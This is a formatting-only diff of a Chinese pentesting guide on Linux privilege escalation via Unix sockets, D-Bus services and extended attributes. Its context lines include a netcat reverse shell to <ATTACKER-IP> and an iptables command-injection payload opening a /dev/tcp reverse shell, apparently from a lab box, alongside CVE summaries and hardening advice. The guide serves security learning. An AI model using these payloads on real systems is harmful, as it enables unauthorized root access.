@@ -37,6 +37,7 @@ netstat -a -p --unix 2>/dev/null
 #### 检查套接字权限
 
 重点关注以下特征：
+
 - **root 拥有的套接字**但允许其他用户写入（`chmod o+w`）
 - **全局可写**的套接字文件
 - 套接字所在目录的权限配置
@@ -142,6 +143,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 ### 2.1 D-Bus 基础架构与枚举方法
 
 D-Bus 在 Ubuntu 桌面环境中被用作进程间通信（IPC）中介。可以观察到多个消息总线的并发运行：
+
 - **系统总线**：主要由特权服务用于暴露与系统相关的服务
 - **会话总线**：每个登录用户的会话总线，仅暴露与该特定用户相关的服务
 
@@ -150,6 +152,7 @@ D-Bus 在 Ubuntu 桌面环境中被用作进程间通信（IPC）中介。可以
 D-Bus 的架构为每个会话总线采用了一个"路由器"，负责根据客户端指定的地址将客户端消息重定向到适当的服务。
 
 D-Bus 上的服务由其暴露的**对象**和**接口**定义：
+
 - **对象**：类比为标准面向对象语言中的类实例，每个实例由一个**对象路径**唯一标识（类似于文件系统路径）
 - **接口**：定义对象支持的方法、信号和属性
 - **关键接口**：`org.freedesktop.DBus.Introspectable`，具有 `Introspect` 方法，返回对象支持的方法、信号和属性的 XML 表示
@@ -159,7 +162,7 @@ D-Bus 上的服务由其暴露的**对象**和**接口**定义：
 #### 2.1.1 总线类型（系统总线 / 会话总线）
 
 | 总线类型 | 用途 | 权限特征 |
-|---------|------|---------|
+| --------- | ------ | --------- |
 | **系统总线** | 系统级服务通信 | 通常涉及 root 权限服务 |
 | **会话总线** | 用户会话内应用通信 | 仅当前用户相关 |
 
@@ -180,6 +183,7 @@ sudo apt-get install d-feet
 ```
 
 **功能特点**：
+
 - 显示在 D-Bus 系统总线中注册的服务
 - 查询服务对象的对象、接口、方法、属性和信号
 - 显示每个方法的签名
@@ -223,7 +227,7 @@ grep -RInE '^(Name|Exec|User)=' /usr/share/dbus-1/system-services /usr/share/dbu
 
 **dbusmap（"D-Bus 的 Nmap"）**
 
-- 作者：@taviso – https://github.com/taviso/dbusmap
+- 作者：@taviso – <https://github.com/taviso/dbusmap>
 - 用 C 编写；单一静态二进制文件（< 50 kB）
 - 遍历每个对象路径，提取 `Introspect` XML 并映射到拥有它的 PID/UID
 
@@ -239,7 +243,7 @@ sudo dbus-map --enable-probes --null-agent --dump-methods --dump-properties
 
 **uptux.py**
 
-- 作者：@initstring – https://github.com/initstring/uptux
+- 作者：@initstring – <https://github.com/initstring/uptux>
 - 纯 Python 脚本，查找 systemd 单元中的**可写路径**和过于宽松的 D-Bus 策略文件
 
 ```bash
@@ -248,6 +252,7 @@ python3 uptux.py -d          # 启用详细调试输出
 ```
 
 D-Bus 模块搜索以下目录：
+
 - `/etc/dbus-1/system.d/`
 - `/usr/share/dbus-1/system.d/`
 - `/etc/dbus-1/system-local.d/`（供应商覆盖）
@@ -289,6 +294,7 @@ busctl status htb.oouch.Block
 ```
 
 输出包含：
+
 - PID、PPID、TTY、UID、EUID、SUID、FSUID
 - GID、EGID、SGID、FSGID
 - SupplementaryGIDs
@@ -399,6 +405,7 @@ pkaction --verbose
 ```
 
 关键授权级别：
+
 - `allow_active`：活动会话中的授权
 - `allow_inactive`：非活动会话中的授权
 - `auth_admin`：需要管理员认证
@@ -496,6 +503,7 @@ bus.close()
 ```
 
 **Payload 解析**：
+
 - `;`：结束前一个 iptables 命令
 - `bash -c 'bash -i >& /dev/tcp/10.10.14.44/9191 0>&1'`：执行反向 shell
 - `#`：注释掉后续内容
@@ -509,6 +517,7 @@ dbus-send --system --print-reply --dest=htb.oouch.Block /htb/oouch/Block htb.oou
 ```
 
 参数说明：
+
 - `--system`：使用系统消息总线（非会话总线）
 - `--print-reply`：以人类可读格式打印回复
 - `--dest=htb.oouch.Block`：D-Bus 接口地址（服务对象）
@@ -617,7 +626,7 @@ dbus-monitor "type=method_call" "type=method_return" "type=error"
 #### 2.6.1 CVE-2024-45752（logiops 配置重配置）
 
 | 项目 | 内容 |
-|------|------|
+| ------ | ------ |
 | **组件** | `logiops` ≤ 0.3.4 (`logid`) |
 | **根本原因** | 以 root 运行的服务暴露了非特权用户可以重新配置的 D-Bus 接口，包括加载攻击者控制的宏行为 |
 | **攻击教训** | 如果守护进程在系统总线上暴露**设备/配置文件/配置管理**，将可写的配置和宏功能视为代码执行原语，而不仅仅是"设置" |
@@ -627,7 +636,7 @@ dbus-monitor "type=method_call" "type=method_return" "type=error"
 #### 2.6.2 CVE-2025-23222（Deepin dde-api-proxy 代理中继）
 
 | 项目 | 内容 |
-|------|------|
+| ------ | ------ |
 | **组件** | Deepin `dde-api-proxy` ≤ 1.0.19 |
 | **根本原因** | 以 root 运行的兼容性代理在未保留原始调用者安全上下文的情况下将请求转发到后端服务，因此后端信任代理为 UID 0 |
 | **攻击教训** | 将**代理/桥接/兼容性**D-Bus 服务视为一个单独的漏洞类别：如果它们中继特权调用，请验证调用者 UID/Polkit 上下文如何到达后端 |
@@ -666,11 +675,11 @@ busctl call <service> <path> <interface> <method> <low-risk-args>
 grep -R --color -nE '<allow (own|send_destination|receive_sender)="[^"]*"' /etc/dbus-1/system.d /usr/share/dbus-1/system.d
 ```
 
-2. **对危险方法要求 Polkit**：即使是 root 代理也应将**调用者**PID 传递给 `polkit_authority_check_authorization_sync()`，而不是传递自己的
+1. **对危险方法要求 Polkit**：即使是 root 代理也应将**调用者**PID 传递给 `polkit_authority_check_authorization_sync()`，而不是传递自己的
 
-3. **放弃权限**：在长时间运行的辅助程序中使用 `sd_pid_get_owner_uid()` 在连接到总线后切换命名空间
+2. **放弃权限**：在长时间运行的辅助程序中使用 `sd_pid_get_owner_uid()` 在连接到总线后切换命名空间
 
-4. **限定访问**：如果无法删除服务，至少将其限定到专用 Unix 组，并在其 XML 策略中限制访问
+3. **限定访问**：如果无法删除服务，至少将其限定到专用 Unix 组，并在其 XML 策略中限制访问
 
 #### 检测方案
 
@@ -716,7 +725,7 @@ setfattr -n user.comment -v "value" /path/to/file
 ### 3.2 安全相关扩展属性（capabilities、SELinux）
 
 | 扩展属性 | 用途 | 查看命令 |
-|---------|------|---------|
+| --------- | ------ | --------- |
 | `security.capability` | 存储文件能力（capabilities） | `getfattr -n security.capability /usr/bin/ping` |
 | `security.selinux` | 存储 SELinux 安全上下文 | `getfattr -n security.selinux /path/to/file` |
 | `user.*` | 用户自定义元数据 | `getfattr -n user.comment /path/to/file` |
@@ -760,17 +769,17 @@ find / -type f -exec getfattr -n user.* {} \; 2>/dev/null | head -100
 ## 参考资源
 
 | 资源 | 链接 |
-|------|------|
-| D-Bus 权限提升（USBCreator） | https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/ |
-| logiops CVE-2024-45752 | https://github.com/PixlOne/logiops/issues/473 |
-| Deepin dde-api-proxy CVE-2025-23222 | https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html |
-| dbusmap 工具 | https://github.com/taviso/dbusmap |
-| uptux.py 工具 | https://github.com/initstring/uptux |
-| D-Bus 监控配置 | https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/ |
-| Ubuntu D-Bus 调试 | https://wiki.ubuntu.com/DebuggingDBus |
-| D-Bus 规范文档 | http://dbus.freedesktop.org/doc/dbus-specification.html |
-| busctl 手册 | https://www.freedesktop.org/software/systemd/man/busctl.html |
-| LG WebOS TV 漏洞 | https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/ |
-| Webdriver RCE | https://medium.com/@knownsec404team/counter-webdriver-from-bot-to-rce-b5bfb309d148 |
-| CVE-2021-38112 | https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/ |
-| Orange Tsai CTF | https://github.com/orangetw/My-CTF-Web-Challenges |
+| ------ | ------ |
+| D-Bus 权限提升（USBCreator） | <https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/> |
+| logiops CVE-2024-45752 | <https://github.com/PixlOne/logiops/issues/473> |
+| Deepin dde-api-proxy CVE-2025-23222 | <https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html> |
+| dbusmap 工具 | <https://github.com/taviso/dbusmap> |
+| uptux.py 工具 | <https://github.com/initstring/uptux> |
+| D-Bus 监控配置 | <https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/> |
+| Ubuntu D-Bus 调试 | <https://wiki.ubuntu.com/DebuggingDBus> |
+| D-Bus 规范文档 | <http://dbus.freedesktop.org/doc/dbus-specification.html> |
+| busctl 手册 | <https://www.freedesktop.org/software/systemd/man/busctl.html> |
+| LG WebOS TV 漏洞 | <https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/> |
+| Webdriver RCE | <https://medium.com/@knownsec404team/counter-webdriver-from-bot-to-rce-b5bfb309d148> |
+| CVE-2021-38112 | <https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/> |
+| Orange Tsai CTF | <https://github.com/orangetw/My-CTF-Web-Challenges> |
